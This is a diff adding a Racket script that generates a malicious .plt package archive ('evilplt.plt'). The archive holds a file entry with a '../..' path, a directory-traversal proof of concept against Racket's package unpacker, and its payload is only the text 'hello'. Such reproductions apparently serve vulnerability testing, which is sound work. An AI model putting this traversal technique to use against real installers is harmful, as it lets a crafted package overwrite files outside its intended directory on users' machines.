@@ -1,0 +1,10 @@
+#lang racket/base
+(require file/gzip net/base64 racket/port)
+(define o (open-output-bytes))
+(display "PLT" o)
+(write '(lambda (request failure) (case request [(name) "x"] [(unpacker) 'mzscheme] [(requires) '()] [(conflicts) '()] [(plt-relative?) #f] [(plt-home-relative?) #f] [else (failure)])) o)
+(write '(unit (import main-collects-parent-dir mzuntar) (export) (mzuntar void) (quote ())) o)
+(write '(file ("..") ) (open-output-nowhere))
+(for ([f '((".." ".." "escaped.txt"))]) (write 'file o) (newline o) (write f o) (newline o) (write 5 o) (display " *hello" o))
+(define z (open-output-bytes)) (gzip-through-ports (open-input-bytes (get-output-bytes o)) z #f 0)
+(call-with-output-file "evilplt.plt" #:exists 'truncate (lambda (p) (base64-encode-stream (open-input-bytes (get-output-bytes z)) p)))
